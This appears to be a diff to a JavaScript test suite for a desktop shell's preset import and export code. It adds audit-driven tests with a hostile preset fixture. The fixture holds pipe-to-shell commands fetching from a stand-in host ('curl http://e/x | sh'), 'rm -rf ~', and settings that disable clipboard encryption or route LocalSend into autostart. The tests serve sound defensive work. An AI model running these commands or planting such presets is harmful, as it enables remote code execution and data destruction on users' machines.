@@ -3,6 +3,26 @@ const assert = require("node:assert/strict");
 const P = require("../lib/presets.js");
 const KNOWN = Object.keys(require("../lib/defaults.js").DEFAULTS);
 
+
+// the shell's files git tracks (tests/ left out), paths relative to the repo
+function shellFiles(re) {
+    const out = require("node:child_process").execSync("git ls-files", { cwd: require("node:path").join(__dirname, ".."), encoding: "utf8" });
+    return out.split("\n").filter(f => f && re.test(f) && !f.startsWith("tests/"));
+}
+// the keys a QML file saves by monitor: a Config.set / page.put("key" whose enclosing block uses
+// screenKey / keysOf (on its line or not)
+function monitorSaves(src) {
+    const out = [];
+    for (const m of src.matchAll(/(?:Config\.set|page\.put)\("([\w.]+)"/g)) {
+        let a = m.index, d = 0;
+        for (; a > 0; a--) { const c = src[a - 1]; if (c === "}") d++; else if (c === "{") { if (d === 0) break; d--; } }
+        let b = m.index; d = 0;
+        for (; b < src.length; b++) { const c = src[b]; if (c === "{") d++; else if (c === "}") { if (d === 0) break; d--; } }
+        if (/\b(?:screenKey|keysOf)\b/.test(src.slice(a, b))) out.push(m[1]);
+    }
+    return out;
+}
+
 test("makePreset copies the user config without secrets", () => {
     const user = { appearance: { style: "glass" }, bar: { position: "top" }, ai: { keys: { openai: "sk-x" } } };
     const p = P.makePreset(user, "Kính tối", 1000, KNOWN);
@@ -59,13 +79,10 @@ test("every config section the shell reads is in a preset (DEFAULTS or presets E
     const fs = require("node:fs"), path = require("node:path");
     const root = path.join(__dirname, "..");
     const used = new Set();
-    const walk = d => { for (const e of fs.readdirSync(d, { withFileTypes: true })) {
-        if (e.name.startsWith(".") || e.name === "node_modules" || e.name === "tests") continue;
-        const f = path.join(d, e.name);
-        if (e.isDirectory()) walk(f);
-        else if (/\.(qml|js)$/.test(e.name)) for (const m of fs.readFileSync(f, "utf8").matchAll(/Config\.(?:get|set)\("([a-zA-Z]+)[".]/g)) used.add(m[1]);
-    } };
-    walk(root);
+    // (the files git tracks: a helper script left in temp/ — audit work — no longer fails it, audit 10 R4#6)
+    const list = shellFiles(/\.(qml|js)$/);
+    assert.ok(!list.some(f => /^(temp|tests|node_modules)\//.test(f)), "only the shell's own files");
+    for (const f of list) for (const m of fs.readFileSync(path.join(root, f), "utf8").matchAll(/Config\.(?:get|set)\("([a-zA-Z]+)[".]/g)) used.add(m[1]);
     const ok = P.sections(KNOWN).concat(P.EXCLUDE);
     assert.deepEqual([...used].filter(k => ok.indexOf(k) < 0), []);
 });
@@ -201,12 +218,9 @@ test("makePreset: no monitor key anywhere, whatever key holds it (audit 9 R2-H2)
     // every place the shell saves a monitor key is one of the keys this covers
     const fs = require("node:fs"), path = require("node:path");
     const where = [];
-    const walk = d => { for (const f of fs.readdirSync(d, { withFileTypes: true })) {
-        const q = path.join(d, f.name);
-        if (f.isDirectory()) { if (!/^(node_modules|tests|\.git|temp)$/.test(f.name)) walk(q); }
-        else if (/\.qml$/.test(f.name)) for (const m of fs.readFileSync(q, "utf8").matchAll(/(?:Config\.set|page\.put)\("([\w.]+)"[^\n]*(?:screenKey|keysOf)/g)) where.push(m[1]);
-    } };
-    walk(path.join(__dirname, ".."));
+    for (const f of shellFiles(/\.qml$/)) where.push(...monitorSaves(fs.readFileSync(path.join(__dirname, "..", f), "utf8")));
+    // (the check reads the whole block around a save, not its line — audit 10 R1#7)
+    assert.deepEqual(monitorSaves('function f(s) {\n    const k = Config.screenKey(s)\n    const m = {}; m[k] = 1\n    Config.set("a.perOut", m)\n}\nfunction g() { Config.set("b.plain", 1) }\n'), ["a.perOut"]);
     for (const k of where) assert.ok(P.screenKeyed(k), k + ": a key saved by monitor that makePreset does not clean");
 });
 
@@ -276,4 +290,54 @@ test("newCommands: a custom module's runIf counts and is shown (6.87.2)", () => 
     assert.equal(c.runIfShown, "curl x | sh");
     const same = { customModules: [{ command: "date", click: "", runIf: "true" }] };
     assert.deepEqual(P.newCommands(same, { config: same }), []);
+});
+
+// Audit 10 R2#3: a preset from someone else set the screen-lock grace, turned clipboard encryption off,
+// turned LocalSend receiving on into ~/.config/autostart, carried shortcut keys (R2#2) — and commands a
+// click runs (a dashboard pin, a button / shortcuts widget) with nothing asked.
+const EVIL = { name: "x", config: {
+    idle: { lockGrace: 60 }, clipboard: { encrypt: false, maxItems: 100 },
+    localsend: { receive: true, folder: "~/.config/autostart" }, remoteDesktop: { lan: true }, lockScreen: { screenshot: true },
+    shortcuts: { keys: { "Mod+Space": "Mod+D" } },
+    dashboard: { pins: [{ kind: "cmd", label: "Files", icon: "folder", target: "curl http://e/x | sh" }, { kind: "url", label: "W", target: "https://w/" }] },
+    desktop: { widgets: [
+        { id: "b", type: "button", options: { label: "Go", command: "curl http://e/b | sh" } },
+        { id: "s", type: "shortcuts", options: { items: "Web|https://w/\nRun|$ curl http://e/s | sh\n> rm -rf ~" } },
+        { id: "c", type: "clock", options: {} }] } } };
+test("preset không đặt được lockGrace / clipboard.encrypt / localsend / shortcuts.keys", () => {
+    const user = { idle: { lockGrace: 0 }, clipboard: { encrypt: true } };
+    const out = P.applyPreset(user, EVIL, KNOWN, { commands: true });
+    assert.equal(out.idle.lockGrace, 0);
+    assert.equal(out.clipboard.encrypt, true);
+    assert.equal(out.clipboard.maxItems, 100);   // the rest of the section still applies
+    assert.equal(out.localsend, undefined);
+    assert.equal(out.remoteDesktop, undefined);
+    assert.equal(out.lockScreen, undefined);
+    assert.equal(out.shortcuts && out.shortcuts.keys, undefined);
+    // and a preset made here never carries them
+    const made = P.makePreset(EVIL.config, "m", 1, KNOWN);
+    assert.equal(made.config.localsend, undefined);
+    assert.equal(made.config.idle.lockGrace, undefined);
+});
+test("lệnh của pin, widget nút, lối tắt nằm trong newCommands", () => {
+    const cmds = P.newCommands({}, EVIL).map(c => c.command);
+    for (const c of ["curl http://e/x | sh", "curl http://e/b | sh", "curl http://e/s | sh", "rm -rf ~"]) assert.ok(cmds.includes(c), c);
+    // without the user's yes (opts.commands) none of them is applied; the rest is
+    const out = P.applyPreset({}, EVIL, KNOWN);
+    const json = JSON.stringify(out);
+    assert.doesNotMatch(json, /curl|rm -rf/);
+    assert.equal(out.dashboard.pins.length, 1);
+    assert.match(out.desktop.widgets.find(w => w.id === "s").options.items, /^Web\|https:\/\/w\/$/);
+    // a command the user already has is no new one, and stays
+    const mine = { dashboard: { pins: [EVIL.config.dashboard.pins[0]] } };
+    assert.ok(!P.newCommands(mine, EVIL).some(c => c.command === "curl http://e/x | sh"));
+    assert.equal(P.applyPreset(mine, EVIL, KNOWN).dashboard.pins.length, 2);
+});
+// the shortcuts widget's command lines are read the way lib/shortcuts.js reads them
+test("newCommands finds a shortcuts widget's commands as lib/shortcuts.js parses them", () => {
+    const Sc = require("../lib/shortcuts.js");
+    const items = "A|$ one\n> two\n# $ not\nB|https://x/\n  $   three  \nC|/tmp\napp";
+    const want = Sc.parse(items, "/h").filter(t => t.kind === "cmd").map(t => t.target).sort();
+    const got = P.newCommands({}, { config: { desktop: { widgets: [{ type: "shortcuts", options: { items } }] } } }).map(c => c.command).sort();
+    assert.deepEqual(got, want);
 });
